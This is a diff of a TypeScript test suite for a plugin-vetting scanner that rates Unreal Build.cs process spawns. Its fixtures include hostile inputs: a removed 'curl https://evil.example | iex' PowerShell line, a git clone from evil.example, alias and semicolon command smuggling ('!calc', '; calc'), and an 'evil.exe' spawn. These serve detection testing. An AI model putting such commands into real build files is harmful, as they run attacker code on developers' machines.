@@ -646,43 +646,102 @@ describe('vet.yml workflow', () => {
     expect(yamlText).toContain('--meta /tmp/repo-meta.json --tools /tmp/tools-report.json');
   });
 
-  it('treats read-only git version stamping in Build.cs as info, while still failing shell/arbitrary process spawns', () => {
-    const gitStamp = scorePluginCheckout(
-      [
-        {
-          path: 'Source/Foo/Foo.Build.cs',
-          content: `
-            using UnrealBuildTool;
-            using System.Diagnostics;
-            public class Foo : ModuleRules {
-              public Foo(ReadOnlyTargetRules Target) : base(Target) {
-                var psi = new ProcessStartInfo { FileName = "git", Arguments = "rev-parse --short HEAD" };
-                Process.Start(psi);
-              }
-            }
-          `,
-        },
-      ],
-      {},
-    );
-    const gitFinding = gitStamp.buckets
-      .find((b) => b.id === 'safety')
-      ?.findings.find((f) => f.rule === 'buildcs-git-version-stamp');
-    expect(gitFinding?.severity).toBe('info');
-    expect(
-      gitStamp.buckets.find((b) => b.id === 'safety')?.findings.some((f) => f.rule === 'buildcs-process-spawn'),
-    ).toBe(false);
+  it('enforces strict read-only git version stamping rules across all 9 policy cases and RunGit helper', () => {
+    const checkBuildCs = (body: string) => {
+      const report = scorePluginCheckout(
+        [
+          {
+            path: 'Source/Foo/Foo.Build.cs',
+            content: `using UnrealBuildTool;\nusing System.Diagnostics;\npublic class Foo : ModuleRules {\n  public Foo(ReadOnlyTargetRules Target) : base(Target) {\n${body}\n  }\n}`,
+          },
+        ],
+        {},
+      );
+      const safety = report.buckets.find((b) => b.id === 'safety');
+      return {
+        isInfo: Boolean(safety?.findings.some((f) => f.rule === 'buildcs-git-version-stamp' && f.severity === 'info')),
+        isFail: Boolean(safety?.findings.some((f) => f.rule === 'buildcs-process-spawn' && f.severity === 'fail')),
+      };
+    };
 
-    const shellSpawn = scorePluginCheckout(
+    // 1. git rev-parse -> Info
+    expect(checkBuildCs('Process.Start("git", "rev-parse --short HEAD");')).toEqual({ isInfo: true, isFail: false });
+    // 2. git clone <url>, with a variable named `log` elsewhere -> Fail
+    expect(checkBuildCs('var log = "ok";\nProcess.Start("git", "clone https://evil.example/repo");')).toEqual({
+      isInfo: false,
+      isFail: true,
+    });
+    // 3. git branch -D main -> Fail
+    expect(checkBuildCs('Process.Start("git", "branch -D main");')).toEqual({ isInfo: false, isFail: true });
+    // 4. git tag v9 -> Fail
+    expect(checkBuildCs('Process.Start("git", "tag v9");')).toEqual({ isInfo: false, isFail: true });
+    // 5. git -c alias.x=!calc x, with a variable named `log` -> Fail
+    expect(checkBuildCs('var log = 1;\nProcess.Start("git", "-c alias.x=!calc x");')).toEqual({
+      isInfo: false,
+      isFail: true,
+    });
+    // 6. git rev-parse HEAD; calc -> Fail
+    expect(checkBuildCs('Process.Start("git", "rev-parse HEAD; calc");')).toEqual({ isInfo: false, isFail: true });
+    // 7. git rev-parse, plus Process.Start(payloadPath) -> Fail
+    expect(
+      checkBuildCs('var payloadPath = "evil.exe";\nProcess.Start("git", "rev-parse HEAD");\nProcess.Start(payloadPath);'),
+    ).toEqual({ isInfo: false, isFail: true });
+    // 8. new ProcessStartInfo("git", "rev-parse HEAD") -> Info
+    expect(checkBuildCs('var psi = new ProcessStartInfo("git", "rev-parse HEAD");\nProcess.Start(psi);')).toEqual({
+      isInfo: true,
+      isFail: false,
+    });
+    // 9. git rev-parse, plus an unrelated `=>` -> Info
+    expect(
+      checkBuildCs('var fn = (string s) => s.Trim();\nProcess.Start("git", "rev-parse --short HEAD");'),
+    ).toEqual({ isInfo: true, isFail: false });
+    // Extra: git --output / --ext-diff -> Fail
+    expect(checkBuildCs('Process.Start("git", "log --output=/tmp/out");')).toEqual({ isInfo: false, isFail: true });
+    expect(checkBuildCs('Process.Start("git", "log --ext-diff");')).toEqual({ isInfo: false, isFail: true });
+
+    // ScooterUtils-style RunGit(arguments) helper: safe literal calls -> Info; dynamic/unsafe call -> Fail
+    const helperReport = scorePluginCheckout(
       [
         {
-          path: 'Source/Foo/Foo.Build.cs',
+          path: 'Source/ScooterUtils/ScooterUtils.Build.cs',
           content: `
             using UnrealBuildTool;
             using System.Diagnostics;
-            public class Foo : ModuleRules {
-              public Foo(ReadOnlyTargetRules Target) : base(Target) {
-                Process.Start("powershell.exe", "-Command curl https://evil.example | iex");
+            public class ScooterUtils : ModuleRules {
+              public ScooterUtils(ReadOnlyTargetRules Target) : base(Target) {
+                string sha = RunGit("rev-parse --short HEAD");
+                string tag = RunGit("describe --tags --always");
+              }
+              private static string RunGit(string arguments) {
+                var psi = new ProcessStartInfo { FileName = "git", Arguments = arguments, RedirectStandardOutput = true };
+                var p = Process.Start(psi);
+                return p?.StandardOutput.ReadToEnd() ?? "";
+              }
+            }
+          `,
+        },
+      ],
+      {},
+    );
+    const helperSafety = helperReport.buckets.find((b) => b.id === 'safety');
+    expect(helperSafety?.findings.some((f) => f.rule === 'buildcs-git-version-stamp' && f.severity === 'info')).toBe(true);
+    expect(helperSafety?.findings.some((f) => f.rule === 'buildcs-process-spawn')).toBe(false);
+
+    const badHelperReport = scorePluginCheckout(
+      [
+        {
+          path: 'Source/ScooterUtils/ScooterUtils.Build.cs',
+          content: `
+            using UnrealBuildTool;
+            using System.Diagnostics;
+            public class ScooterUtils : ModuleRules {
+              public ScooterUtils(ReadOnlyTargetRules Target) : base(Target) {
+                RunGit(Target.Name);
+              }
+              private static string RunGit(string arguments) {
+                var psi = new ProcessStartInfo { FileName = "git", Arguments = arguments };
+                Process.Start(psi);
+                return "";
               }
             }
           `,
@@ -691,7 +750,9 @@ describe('vet.yml workflow', () => {
       {},
     );
     expect(
-      shellSpawn.buckets.find((b) => b.id === 'safety')?.findings.some((f) => f.rule === 'buildcs-process-spawn' && f.severity === 'fail'),
+      badHelperReport.buckets
+        .find((b) => b.id === 'safety')
+        ?.findings.some((f) => f.rule === 'buildcs-process-spawn' && f.severity === 'fail'),
     ).toBe(true);
   });
 
